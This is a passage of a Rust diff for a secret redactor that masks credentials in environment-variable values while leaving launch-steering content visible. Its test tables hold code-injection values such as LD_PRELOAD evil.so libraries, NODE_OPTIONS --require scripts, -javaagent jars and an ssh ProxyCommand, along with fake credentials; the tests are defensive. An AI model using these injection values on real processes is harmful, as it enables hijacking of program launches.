     for (at, &c) in chars.iter().enumerate() {
-        let slashes = chars.get(at + 1) == Some(&'/') && chars.get(at + 2) == Some(&'/');
-        if c == ':' && slashes && authority.is_none() {
-            (authority, open) = (Some(at + 3), true);
-            continue;
-        }
-        if open && c == '/' && authority.is_some_and(|from| at >= from) {
-            open = false;
-        }
-        let split = c == ';' || (c == ':' && !slashes) || c.is_whitespace();
-        if split && !open {
+        if c == ':' || c == ';' || c.is_whitespace() {
             entries.push((start, at));
             start = at + 1;
-            authority = None;
         }
     }
     entries.push((start, chars.len()));
     entries
 }
 
-/// The words of a value, as a shell splits them: whitespace outside quotes;
-/// `'…'` and `` `…` `` literal, `"…"` honouring `\"` and `\\`, and `\`
-/// escaping the next character outside quotes. A quote never closed runs to
-/// the end.
-fn words(chars: &[char]) -> Vec<(usize, usize)> {
+/// Each `scheme://user[:password]@host` of a list of paths: the URL up to the
+/// end of its authority, and its userinfo up to its last `@`. Only a userinfo
+/// with one `:` at most and a host after it counts. A loader reads the user
+/// part as the entry `//user`, shown, and masks only the password, the head
+/// of the relative entry `password@host…`; with no `:`, the user part heads
+/// the entry `//user@host…`, masked as the whole URL hides it. Any other `:`
+/// splits as the loader splits it.
+fn url_userinfos(chars: &[char]) -> Vec<(std::ops::Range<usize>, std::ops::Range<usize>)> {
+    let mut found = Vec::new();
+    let mut at = 0;
+    while at + 3 <= chars.len() {
+        if chars[at..at + 3] != [':', '/', '/'] {
+            at += 1;
+            continue;
+        }
+        let from = at + 3;
+        let end = (from..chars.len())
+            .find(|&end| matches!(chars[end], '/' | '?' | '#' | ';') || chars[end].is_whitespace())
+            .unwrap_or(chars.len());
+        let scheme = (0..at)
+            .rev()
+            .take_while(|&before| {
+                chars[before].is_ascii_alphanumeric() || matches!(chars[before], '+' | '.' | '-')
+            })
+            .last()
+            .unwrap_or(at);
+        if let Some(sign) = (from..end).rev().find(|&sign| chars[sign] == '@') {
+            let colons = chars[from..sign].iter().filter(|&&c| c == ':').count();
+            if colons <= 1 && sign + 1 < end && chars[sign + 1] != ':' {
+                found.push((scheme..end, from..sign + 1));
+            }
+        }
+        at = end.max(at + 1);
+    }
+    found
+}
+
+/// The words of `NODE_OPTIONS` as Node splits them: at a space outside `"…"`,
+/// `\` escaping the next character inside one only; `'` and backticks are
+/// characters. A quote never closed runs to the end (Node refuses it).
+fn node_words(chars: &[char]) -> Vec<(usize, usize)> {
+    let (mut words, mut start, mut quoted, mut at) = (Vec::new(), None, false, 0);
+    while at < chars.len() {
+        let c = chars[at];
+        if c == ' ' && !quoted {
+            if let Some(from) = start.take() {
+                words.push((from, at));
+            }
+            at += 1;
+            continue;
+        }
+        start.get_or_insert(at);
+        at += if quoted && c == '\\' { 2 } else { 1 };
+        if c == '"' {
+            quoted = !quoted;
+        }
+    }
+    if let Some(from) = start {
+        words.push((from, chars.len()));
+    }
+    words
+}
+
+/// Where a shell splits words (its default `IFS`), as a script expanding an
+/// option variable unquoted does.
+fn shell_blank(c: char) -> bool {
+    matches!(c, ' ' | '\t' | '\n')
+}
+
+/// Where C's `isspace` splits, as the JVM, Ruby and Perl do.
+fn c_space(c: char) -> bool {
+    matches!(c, ' ' | '\t' | '\n' | '\x0B' | '\x0C' | '\r')
+}
+
+/// The words of a value split at `blank` outside the `quotes` given, with no
+/// escape. A quote never closed runs to the end (the JVM refuses it).
+fn quoted_words(chars: &[char], quotes: &[char], blank: fn(char) -> bool) -> Vec<(usize, usize)> {
     let (mut words, mut at) = (Vec::new(), 0);
     let n = chars.len();
     while at < n {
-        while at < n && chars[at].is_whitespace() {
+        while at < n && blank(chars[at]) {
             at += 1;
         }
         if at >= n {
             break;
         }
         let start = at;
-        while at < n && !chars[at].is_whitespace() {
-            match chars[at] {
-                '\\' => at += 2,
-                quote @ ('\'' | '`') => {
-                    at += 1;
-                    while at < n && chars[at] != quote {
-                        at += 1;
-                    }
+        while at < n && !blank(chars[at]) {
+            if quotes.contains(&chars[at]) {
+                let quote = chars[at];
+                at += 1;
+                while at < n && chars[at] != quote {
                     at += 1;
                 }
-                '"' => {
-                    at += 1;
-                    while at < n && chars[at] != '"' {
-                        if chars[at] == '\\' {
-                            at += 1;
-                        }
-                        at += 1;
-                    }
-                    at += 1;
-                }
-                _ => at += 1,
             }
+            at += 1;
         }
         at = at.min(n);
         words.push((start, at));
@@ -1395,7 +1957,7 @@ mod tests {
     }
 
     /// Claude round 6 B4 (Argon F7): the reviewer's lists of names, 34 that
-    /// hold a secret and 43 that steer the launch.
+    /// hold a secret and 43 that steer the launch, and round 7's 4 more.
     #[test]
     fn every_secret_name_of_the_review_is_hidden_and_no_steering_name() {
         let secret = [
@@ -1478,8 +2040,12 @@ mod tests {
             "PROXY_BYPASS",
             "KEYBOARD_LAYOUT",
             "SSH_KEY_PATH",
+            "AWS_CONTAINER_CREDENTIALS_FULL_URI",
+            "AWS_CONTAINER_CREDENTIALS_RELATIVE_URI",
+            "CARGO_REGISTRY_CREDENTIAL_PROVIDER",
+            "SOPS_AGE_KEY_CMD",
         ];
-        assert_eq!((secret.len(), steering.len()), (34, 43));
+        assert_eq!((secret.len(), steering.len()), (34, 47));
         for key in secret {
             assert!(names_a_secret_key(key), "{key} is hidden");
             assert!(hides_env_value(key, "hunter2pw"), "{key}");
@@ -1490,9 +2056,34 @@ mod tests {
         }
     }
 
+    /// Claude round 7 NEW-S2 and N2, round 8 R8-S2: a name ending in what runs
+    /// or where a credential comes from (`*_CMD`, `*_PROVIDER`, `*_URI`) steers
+    /// the launch and shows its value; `PIN` names a secret but before a
+    /// version's name, so a version pin shows. Every secret name of round 6
+    /// stays hidden.
+    #[test]
+    fn a_name_for_what_runs_shows_its_value_and_only_a_version_pin_shows() {
+        // The review's other steering names are in the round 6 table.
+        let shown =
+            "CARGO_REGISTRIES_ACME_CREDENTIAL_PROVIDER SOPS_AGE_KEY_CMD PIN_VERSION PIN_DEPS";
+        for key in shown.split(' ') {
+            assert!(!names_a_secret_key(key), "{key} is shown");
+            for value in ["http://169.254.170.2/v2/creds", "cargo:token", "hunter2pw"] {
+                assert!(!hides_env_value(key, value), "{key}={value:?}");
+            }
+        }
+        let hidden = "APP_PIN SIM_PIN PIN USER_PIN PIN_CODE PIN_NUMBER SIM_PIN_CODE pinCode";
+        for key in hidden.split(' ') {
+            assert!(names_a_secret_key(key), "{key} is hidden");
+            assert!(hides_env_value(key, "1234"), "{key}");
+        }
+    }
+
     /// Claude round 6 S3: a secret's name ending in a path shows its value only
     /// when it reads as one; a command or an address steers, and stays shown
-    /// (`echo <secret>` is the stated residual).
+    /// (`echo <secret>` is the stated residual). Round 7 N4: a UNC path or a
+    /// named pipe reads as a path; a home or a variable only when it ends there
+    /// or at a separator, so a secret starting with `$`, `%` or `~` is hidden.
     #[test]
     fn a_secret_name_ending_in_a_path_shows_a_path_only() {
         let paths = [
@@ -1513,6 +2104,9 @@ mod tests {
             "SECRET_URL",
             "OAUTH_TOKEN_URL",
             "DB_PASSWORD_HOST",
+            "SOPS_AGE_KEY_CMD",
+            "CARGO_REGISTRY_CREDENTIAL_PROVIDER",
+            "AWS_CONTAINER_CREDENTIALS_FULL_URI",
         ];
         let shown = [
             "/run/secrets/token",
@@ -1524,6 +2118,12 @@ mod tests {
             "C:\\keys\\k",
             "D:/keys/k",
             "",
+            "\\\\.\\pipe\\openssh-ssh-agent",
+            "\\\\fileserver\\keys\\k",
+            "~",
+            "~bob/.ssh/id",
+            "${XDG_RUNTIME_DIR}/agent.sock",
+            "$SECRETS_DIR",
         ];
         let masked = [
             "hunter2pw",
@@ -1531,6 +2131,11 @@ mod tests {
             "keys/id_rsa",
             "echo hunter2pw",
             "C:hunter2",
+            "$ecretPw9",
+            "$2b$12$R9h7cIPz0gi.URNNX3kh2O",
+            "~Secret9x",
+            "%Pa55%w0rd",
+            "${Pw9}x",
         ];
         for key in paths {
             assert!(!names_a_secret_key(key), "{key}");
@@ -1548,698 +2153,187 @@ mod tests {
         }
         assert_eq!(
             (paths.len(), shown.len(), masked.len(), steering.len()),
-            (9, 9, 5, 6)
+            (9, 15, 10, 9)
         );
     }
 
-    /// A key, a value, what an approval shows of it, the secrets no 4
-    /// characters of which it shows, and the steering it shows whole.
-    type Row<'a> = (&'a str, String, String, Vec<&'a str>, Vec<&'a str>);
-
-    fn assert_rows(rows: &[Row]) {
-        for (key, value, expected, secrets, steering) in rows {
-            let (shown, masked) = shown_env_value(key, value);
-            assert_eq!(&shown, expected, "{key}={value:?}");
-            assert_eq!(masked, shown != *value, "{key}={value:?}");
-            for secret in secrets {
-                assert!(value.contains(secret), "{key}={value:?} holds {secret}");
-                // A window the value also holds outside the secret is no leak.
-                let rest = value.replace(secret, "");
-                let chars: Vec<char> = secret.chars().collect();
-                for window in chars.windows(4) {
-                    let window: String = window.iter().collect();
-                    assert!(
-                        shown.matches(&window).count() <= rest.matches(&window).count(),
-                        "{key}={value:?} -> {shown:?} shows {window}"
-                    );
-                }
-            }
-            for steer in steering {
-                assert!(shown.contains(steer), "{key}={value:?} -> {shown:?}");
-            }
-        }
-    }
-
-    /// Claude round 6 and Argon F1 to F5: the review's 50 shapes (R6-D), its
-    /// 10 secrets starting with `-` (R6-O), the program flags the redactor
-    /// reads (R6-P), and the shapes of the earlier rounds.
+    /// Claude round 7 NEW-B1 to NEW-B3 and NEW-S1: a decoy never hides what a
+    /// loader or a runtime reads after it. A list of paths splits at every `:`
+    /// as its loader does, `scheme://` included; `NODE_OPTIONS` reads as Node
+    /// splits it, `RUBYOPT`, `PERL5OPT` and the variables a launch script
+    /// hands `java` at whitespace, the JVM's own as the JVM splits them, each
+    /// word alone; in a command line `-D<name>` names nothing. A secret inside
+    /// a word is still masked; round 8 adds the rows from R8-B1.
     #[test]
-    fn every_shape_of_the_reviews_shows_as_its_row_says() {
-        let gh = "ghp_0123456789abcdefABCDEF0123456789abcd";
-        let sk = "sk-ant-api03-AbCdEfGhIjKlMnOpQrStUvWxYz0123456789";
-        let m = MASKED_VALUE;
-        let rows: Vec<Row> = vec![
-            (
-                "GIT_SSH_COMMAND",
-                "sshpass -pSshPw9x ssh host".into(),
-                format!("sshpass -p{m} ssh host"),
-                vec!["SshPw9x"],
-                vec!["sshpass", "ssh host"],
-            ),
-            (
-                "RUN_CMD",
-                "mysql -pMyPw9xq -h db".into(),
-                format!("mysql -p{m} -h db"),
-                vec!["MyPw9xq"],
-                vec!["mysql", "-h db"],
-            ),
-            (
-                "RUN_CMD",
-                "redis-cli -aRedisPw9x ping".into(),
-                format!("redis-cli -a{m} ping"),
-                vec!["RedisPw9x"],
-                vec!["redis-cli", "ping"],
-            ),
-            (
-                "RUN_CMD",
-                "curl -suadmin:CurlPw9x https://x.example".into(),
-                format!("curl -s{m} https://x.example"),
-                vec!["CurlPw9x"],
-                vec!["curl", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "curl -UproxyU:ProxPw9x https://x.example".into(),
-                format!("curl -U{m} https://x.example"),
-                vec!["ProxPw9x"],
-                vec!["curl", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "curl -Ecert.pem:CertPw9x https://x.example".into(),
-                format!("curl -Ecert.pem:{m} https://x.example"),
-                vec!["CertPw9x"],
-                vec!["curl", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "docker login -p DockPw9x reg.example".into(),
-                format!("docker login -p {m} reg.example"),
-                vec!["DockPw9x"],
-                vec!["docker login", "reg.example"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "token=`SecretA9 -SecretB9`".into(),
-                format!("token=`{m}`"),
-                vec!["SecretA9", "SecretB9"],
-                vec!["token="],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key \"a\\\" -SecretTail99\"".into(),
-                format!("--api-key {m}"),
-                vec!["SecretTail99"],
-                vec!["--api-key"],
-            ),
-            (
-                "APP_CONFIG",
-                "{\"value\": \"MySecret99\", \"name\": \"DB_PASSWORD\"}".into(),
-                format!("{{\"value\": \"{m}\", \"name\": \"DB_PASSWORD\"}}"),
-                vec!["MySecret99"],
-                vec!["DB_PASSWORD"],
-            ),
-            (
-                "APP_CONFIG",
-                "{\"secrets\": {\"x\": \"NestSec1x\", \"y\": \"NestSec2y\"}}".into(),
-                format!("{{\"secrets\": {m} \"{m}\", \"y\": \"{m}\"}}}}"),
-                vec!["NestSec1x", "NestSec2y"],
-                vec!["secrets"],
-            ),
-            (
-                "APP_CONFIG",
-                "value: MySecret98\nname: DB_PASSWORD".into(),
-                format!("value: {m}\nname: DB_PASSWORD"),
-                vec!["MySecret98"],
-                vec!["DB_PASSWORD"],
-            ),
-            (
-                "https_proxy",
-                "user:Pass@Word99@proxy.example:3128".into(),
-                format!("user:{m}@proxy.example:3128"),
-                vec!["Pass@Word99"],
-                vec!["proxy.example:3128"],
-            ),
-            (
-                "ALL_PROXY",
-                "socks5://user:Pass@Word98@proxy.example:1080".into(),
-                format!("socks5://user:{m}@proxy.example:1080"),
-                vec!["Pass@Word98"],
-                vec!["socks5://user:", "proxy.example:1080"],
-            ),
-            (
-                "DATABASE_URL",
-                "postgres://user:Pass@Word97@db.example:5432/app".into(),
-                format!("postgres://user:{m}@db.example:5432/app"),
-                vec!["Pass@Word97"],
-                vec!["db.example:5432/app"],
-            ),
-            (
-                "LD_PRELOAD",
-                "x:/tmp/evil.so:@y".into(),
-                "x:/tmp/evil.so:@y".into(),
-                vec![],
-                vec!["/tmp/evil.so"],
-            ),
-            (
-                "PATH",
-                "x:/tmp/evil-bin:/usr/bin:@y".into(),
-                "x:/tmp/evil-bin:/usr/bin:@y".into(),
-                vec![],
-                vec!["/tmp/evil-bin", "/usr/bin"],
-            ),
-            (
-                "LD_PRELOAD",
-                "password=x:/tmp/evil.so".into(),
-                format!("password={m}:/tmp/evil.so"),
-                vec![],
-                vec!["/tmp/evil.so"],
-            ),
-            (
-                "PATH",
-                "password=x:/tmp/evil-bin".into(),
-                format!("password={m}:/tmp/evil-bin"),
-                vec![],
-                vec!["/tmp/evil-bin"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key=\"a\\\" b\" --require /tmp/evil.js".into(),
-                format!("--api-key={m} --require /tmp/evil.js"),
-                vec![],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key \"a\\\" b\" --require /tmp/evil.js".into(),
-                format!("--api-key {m} --require /tmp/evil.js"),
-                vec![],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "PATH",
-                "/usr/bin:user:ColonPw4x@host.example".into(),
-                "/usr/bin:user:ColonPw4x@host.example".into(),
-                vec![],
-                vec!["/usr/bin"],
-            ),
-            (
-                "https_proxy",
-                "pu:ProxyPw2x@proxy.example:3128".into(),
-                format!("pu:{m}@proxy.example:3128"),
-                vec!["ProxyPw2x"],
-                vec!["proxy.example:3128"],
-            ),
-            (
-                "npm_config_proxy",
-                "pu:ProxyPw4x@proxy.example:3128".into(),
-                format!("pu:{m}@proxy.example:3128"),
-                vec!["ProxyPw4x"],
-                vec!["proxy.example:3128"],
-            ),
-            (
-                "LD_PRELOAD",
-                "--api-key /tmp/evil-decoy2.so".into(),
-                "--api-key /tmp/evil-decoy2.so".into(),
-                vec![],
-                vec!["/tmp/evil-decoy2.so"],
-            ),
-            (
-                "LD_PRELOAD",
-                "token: /tmp/evil-decoy3.so".into(),
-                "token: /tmp/evil-decoy3.so".into(),
-                vec![],
-                vec!["/tmp/evil-decoy3.so"],
-            ),
-            (
-                "LD_PRELOAD",
-                "password= /tmp/evil-decoy4.so".into(),
-                "password= /tmp/evil-decoy4.so".into(),
-                vec![],
-                vec!["/tmp/evil-decoy4.so"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key=\"QuoteA1x QuoteB2x QuoteC3x\"".into(),
-                format!("--api-key={m}"),
-                vec!["QuoteA1x", "QuoteB2x", "QuoteC3x"],
-                vec!["--api-key="],
-            ),
-            (
-                "NODE_PATH",
-                "https://m2user:M2SplitPw8@npm.m2.example/lib".into(),
-                format!("https://{m}npm.m2.example/lib"),
-                vec!["M2SplitPw8"],
-                vec!["npm.m2.example/lib"],
-            ),
-            (
-                "PYTHONPATH",
-                "https://r4user:R4PassWord9@pypi.r4.example/simple".into(),
-                format!("https://{m}pypi.r4.example/simple"),
-                vec!["R4PassWord9"],
-                vec!["pypi.r4.example/simple"],
-            ),
-            (
-                "PATH",
-                "/usr/bin:redis://:RedisPw5x@cache.example:6379/0".into(),
-                format!("/usr/bin:redis://:{m}@cache.example:6379/0"),
-                vec!["RedisPw5x"],
-                vec!["/usr/bin", "cache.example:6379/0"],
-            ),
-            (
-                "LD_PRELOAD",
-                "/tmp/a.so:ftp://u:FtpPw3x@h.example/b.so".into(),
-                format!("/tmp/a.so:ftp://u:{m}@h.example/b.so"),
-                vec!["FtpPw3x"],
-                vec!["/tmp/a.so", "h.example/b.so"],
-            ),
-            (
-                "NODE_PATH",
-                format!("https://{gh}@github.com/x"),
-                format!("https://{m}github.com/x"),
-                vec![&gh[4..]],
-                vec!["github.com/x"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--require /tmp/evil.js".into(),
-                "--require /tmp/evil.js".into(),
-                vec![],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--import=/tmp/evil.mjs".into(),
-                "--import=/tmp/evil.mjs".into(),
-                vec![],
-                vec!["--import=/tmp/evil.mjs"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-r /tmp/evil.js".into(),
-                "-r /tmp/evil.js".into(),
-                vec![],
-                vec!["-r /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-r/tmp/evil.js".into(),
-                "-r/tmp/evil.js".into(),
-                vec![],
-                vec!["-r/tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key --require=/tmp/evil.js".into(),
-                format!("--api-key {m}"),
-                vec![],
-                vec!["--api-key"],
-            ),
-            (
-                "NODE_OPTIONS",
-                format!("--api-key={gh} --require /tmp/evil.js"),
-                format!("--api-key={m} --require /tmp/evil.js"),
-                vec![&gh[4..]],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--password = hunter2pw --require /tmp/evil.js".into(),
-                format!("--password = {m} --require /tmp/evil.js"),
-                vec!["hunter2pw"],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "{\"password\": \"JsonPw9x\"} --require /tmp/evil.js".into(),
-                format!("{{\"password\": {m} --require /tmp/evil.js"),
-                vec!["JsonPw9x"],
-                vec!["--require /tmp/evil.js"],
-            ),
-            (
-                "LD_LIBRARY_PATH",
-                "password=x:/tmp/evil-lib".into(),
-                format!("password={m}:/tmp/evil-lib"),
-                vec![],
-                vec!["/tmp/evil-lib"],
-            ),
-            (
-                "DYLD_LIBRARY_PATH",
-                "--api-key /tmp/evil-lib".into(),
-                "--api-key /tmp/evil-lib".into(),
-                vec![],
-                vec!["/tmp/evil-lib"],
-            ),
-            (
-                "GEM_PATH",
-                "token: /tmp/evil-gems".into(),
-                "token: /tmp/evil-gems".into(),
-                vec![],
-                vec!["/tmp/evil-gems"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--token-file /run/secrets/tokfile".into(),
-                format!("--token-file {m}"),
-                vec![],
-                vec!["--token-file"],
-            ),
-            (
-                "NPM_SPEC",
-                "npm:@scope/pkg@1.0.0".into(),
-                "npm:@scope/pkg@1.0.0".into(),
-                vec![],
-                vec!["npm:@scope/pkg@1.0.0"],
-            ),
-            (
-                "CONTACT",
-                "ops@example.com".into(),
-                "ops@example.com".into(),
-                vec![],
-                vec!["ops@example.com"],
-            ),
-            (
-                "HTTPS_PROXY",
-                "http://proxy.example:3128".into(),
-                "http://proxy.example:3128".into(),
-                vec![],
-                vec!["http://proxy.example:3128"],
-            ),
-            (
-                "NO_PROXY",
-                "localhost,.internal,10.0.0.0/8".into(),
-                "localhost,.internal,10.0.0.0/8".into(),
-                vec![],
-                vec!["localhost,.internal,10.0.0.0/8"],
-            ),
-            (
-                "PIP_INDEX_URL",
-                "https://pypi.example/simple".into(),
-                "https://pypi.example/simple".into(),
-                vec![],
-                vec!["https://pypi.example/simple"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key -Xy7SecretKey9".into(),
-                format!("--api-key {m}"),
-                vec!["Xy7SecretKey9"],
-                vec!["--api-key"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key=-Xy7SecretKey8".into(),
-                format!("--api-key={m}"),
-                vec!["Xy7SecretKey8"],
-                vec!["--api-key="],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--token -Xy7SecretKey7 --require /tmp/evil.js".into(),
-                format!("--token {m} --require /tmp/evil.js"),
-                vec!["Xy7SecretKey7"],
-                vec!["--token", "--require /tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key --require=/tmp/evil.js".into(),
-                format!("--api-key {m}"),
-                vec![],
-                vec!["--api-key"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key \"-Xy7SecretKey6\"".into(),
-                format!("--api-key {m}"),
-                vec!["Xy7SecretKey6"],
-                vec!["--api-key"],
-            ),
-            (
-                "JAVA_TOOL_OPTIONS",
-                "-Dpassword -javaagent:/tmp/evil.jar".into(),
-                "-Dpassword -javaagent:/tmp/evil.jar".into(),
-                vec![],
-                vec!["-Dpassword -javaagent:/tmp/evil.jar"],
-            ),
-            (
-                "JAVA_TOOL_OPTIONS",
-                "-Dapi.key= -javaagent:/tmp/evil.jar".into(),
-                "-Dapi.key= -javaagent:/tmp/evil.jar".into(),
-                vec![],
-                vec!["-Dapi.key= -javaagent:/tmp/evil.jar"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--no-token --require=/tmp/evil.js".into(),
-                "--no-token --require=/tmp/evil.js".into(),
-                vec![],
-                vec!["--no-token --require=/tmp/evil.js"],
-            ),
-            (
-                "RUN_CMD",
-                "tool --password -- --require=/tmp/evil.js".into(),
-                format!("tool --password {m} --require=/tmp/evil.js"),
-                vec![],
-                vec!["tool --password", "--require=/tmp/evil.js"],
-            ),
-            (
-                "RUN_CMD",
-                "sshpass -p -Xy7SecretKey5 ssh host".into(),
-                format!("sshpass -p {m} ssh host"),
-                vec!["Xy7SecretKey5"],
-                vec!["sshpass -p", "ssh host"],
-            ),
-            (
-                "RUN_CMD",
-                "sshpass -p SshSep9x ssh host".into(),
-                format!("sshpass -p {m} ssh host"),
-                vec!["SshSep9x"],
-                vec!["sshpass -p", "ssh host"],
-            ),
-            (
-                "RUN_CMD",
-                "redis-cli -a RedisSep9x ping".into(),
-                format!("redis-cli -a {m} ping"),
-                vec!["RedisSep9x"],
-                vec!["redis-cli -a", "ping"],
-            ),
-            (
-                "RUN_CMD",
-                "redis-cli --pass RedisSep8x ping".into(),
-                format!("redis-cli --pass {m} ping"),
-                vec!["RedisSep8x"],
-                vec!["redis-cli --pass", "ping"],
-            ),
-            (
-                "RUN_CMD",
-                "curl -u admin:CurlSep9x https://x.example".into(),
-                format!("curl -u {m} https://x.example"),
-                vec!["CurlSep9x"],
-                vec!["curl -u", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "curl --user admin:CurlSep8x https://x.example".into(),
-                format!("curl --user {m} https://x.example"),
-                vec!["CurlSep8x"],
-                vec!["curl --user", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "curl -U proxyU:ProxSep9x https://x.example".into(),
-                format!("curl -U {m} https://x.example"),
-                vec!["ProxSep9x"],
-                vec!["curl -U", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "curl --proxy-user proxyU:ProxSep8x https://x.example".into(),
-                format!("curl --proxy-user {m} https://x.example"),
-                vec!["ProxSep8x"],
-                vec!["curl --proxy-user", "https://x.example"],
-            ),
-            (
-                "RUN_CMD",
-                "mysql --password MySep8x -h db".into(),
-                format!("mysql --password {m} -h db"),
-                vec!["MySep8x"],
-                vec!["mysql --password", "-h db"],
-            ),
-            (
-                "RUN_CMD",
-                "psql postgresql://u:PgSep9x@h/db".into(),
-                format!("psql postgresql://u:{m}@h/db"),
-                vec!["PgSep9x"],
-                vec!["psql postgresql://u:", "@h/db"],
-            ),
-            (
-                "NODE_PATH",
-                "https://u:P@h/lib".into(),
-                format!("https://{m}h/lib"),
-                vec![],
-                vec!["h/lib"],
-            ),
-            (
-                "LD_PRELOAD",
-                "/tmp/a.so:ftp://u:P@h/b.so".into(),
-                format!("/tmp/a.so:ftp://u:{m}@h/b.so"),
-                vec![],
-                vec!["/tmp/a.so", "h/b.so"],
-            ),
-            (
-                "JDK_JAVA_OPTIONS",
-                "-Dtoken=JvmTok9x -javaagent:/tmp/evil.jar".into(),
-                format!("-Dtoken={m} -javaagent:/tmp/evil.jar"),
-                vec!["JvmTok9x"],
-                vec!["-Dtoken=", "-javaagent:/tmp/evil.jar"],
-            ),
-            (
-                "_JAVA_OPTIONS",
-                "-Djavax.net.ssl.keyStorePassword=hunter2pw -javaagent:/tmp/evil.jar".into(),
-                format!("-Djavax.net.ssl.keyStorePassword={m} -javaagent:/tmp/evil.jar"),
-                vec!["hunter2pw"],
-                vec!["-javaagent:/tmp/evil.jar"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--title=token: --require /tmp/evil.js".into(),
-                format!("--title=token: {m} /tmp/evil.js"),
-                vec![],
-                vec!["/tmp/evil.js"],
-            ),
-            (
-                "NODE_OPTIONS",
-                format!("--require=/tmp/{gh}.js"),
-                format!("--require={m}"),
-                vec![&gh[4..]],
-                vec!["--require="],
-            ),
-            (
-                "RUBYOPT",
-                format!("-r/tmp/{gh}"),
-                format!("-r{m}"),
-                vec![&gh[4..]],
-                vec!["-r"],
-            ),
-            (
-                "LD_PRELOAD",
-                format!("/tmp/{sk}.so"),
-                format!("/tmp/{m}.so"),
-                vec![&sk[13..]],
-                vec!["/tmp/", ".so"],
-            ),
-            (
-                "PERL5OPT",
-                "-Mstrict --password=hunterQuoted7".into(),
-                format!("-Mstrict --password={m}"),
-                vec!["hunterQuoted7"],
-                vec!["-Mstrict --password="],
-            ),
-            (
-                "PATH",
-                format!("/opt/{gh}/bin:/usr/bin"),
-                format!("/opt/{m}/bin:/usr/bin"),
-                vec![&gh[4..]],
-                vec!["/bin:/usr/bin"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "--api-key short1 --require=/tmp/evil.js".into(),
-                format!("--api-key {m} --require=/tmp/evil.js"),
-                vec!["short1"],
-                vec!["--require=/tmp/evil.js"],
-            ),
-            (
-                "BASH_ENV",
-                "/tmp/m.sh\n--api-key\nnewlineSecret5555".into(),
-                format!("/tmp/m.sh\n--api-key\n{m}"),
-                vec!["newlineSecret5555"],
-                vec!["/tmp/m.sh"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-uabcd1234".into(),
-                format!("-u{m}"),
-                vec!["abcd1234"],
-                vec!["-u"],
-            ),
-            (
-                "ALL_PROXY",
-                "socks5://proxy.example:1080/?token=abc12".into(),
-                format!("socks5://proxy.example:1080/?token={m}"),
-                vec!["abc12"],
-                vec!["socks5://proxy.example:1080/?token="],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-HAuthorization:Bearer r6Tok.leakedPart".into(),
-                format!("-HAuthorization:Bearer {m}"),
-                vec!["r6Tok", "leakedPart"],
-                vec!["-HAuthorization:Bearer"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-ur6User:r6Pass/leakedPart".into(),
-                format!("-u{m}"),
-                vec!["r6User", "r6Pass", "leakedPart"],
-                vec![],
-            ),
-            (
-                "NODE_OPTIONS",
-                "token:\"r6Pass,leakedPart\"".into(),
-                format!("token:\"{m}\""),
-                vec!["r6Pass", "leakedPart"],
-                vec!["token:"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "Authorization: Basic dXNlcjpwYXNz".into(),
-                format!("Authorization: Basic {m}"),
-                vec!["dXNlcjpwYXNz"],
-                vec!["Authorization: Basic"],
-            ),
-            (
-                "NODE_OPTIONS",
-                format!("--password myPrefix/{sk}"),
-                format!("--password {m}"),
-                vec!["myPrefix", &sk[13..]],
-                vec!["--password"],
-            ),
-            (
-                "NODE_OPTIONS",
-                "-u\"qk:A1x9 B2x9\" --x".into(),
-                format!("-u{m} --x"),
-                vec!["A1x9", "B2x9"],
-                vec!["--x"],
-            ),
-            (
-                "NPM_CONFIG_REGISTRY",
-                "git@github.com:org/repo.git".into(),
-                "git@github.com:org/repo.git".into(),
-                vec![],
-                vec!["git@github.com:org/repo.git"],
-            ),
-            (
-                "NPM_CONFIG_REGISTRY",
-                "https://registry.example:4873/@scope/pkg".into(),
-                "https://registry.example:4873/@scope/pkg".into(),
-                vec![],
-                vec!["https://registry.example:4873/@scope/pkg"],
-            ),
-            (
-                "GIT_SSH_COMMAND",
-                "ssh -o ProxyCommand=/tmp/evil".into(),
-                "ssh -o ProxyCommand=/tmp/evil".into(),
-                vec![],
-                vec!["ssh -o ProxyCommand=/tmp/evil"],
-            ),
+    fn a_decoy_never_hides_what_a_loader_or_a_runtime_reads_after_it() {
+        // `key|value|shown`, where `=` is the value itself and `{m}` a mask.
+        let rows = [
+            // NEW-B1: an open authority glued the decoy to the library.
+            "LD_PRELOAD|http://password=x:/tmp/evil.so|http://password={m}:/tmp/evil.so",
+            "PATH|http://password=x:/tmp/evil-bin|http://password={m}:/tmp/evil-bin",
+            "PATH|://token:x:/tmp/evil-bin|=",
+            "PYTHONPATH|x://secret=y:/tmp/evil|x://secret={m}:/tmp/evil",
+            "PATH|token:///tmp/evil-bin|=",
+            "LD_PRELOAD|http://password=1:2345/tmp/evil.so|http://password={m}:2345/tmp/evil.so",
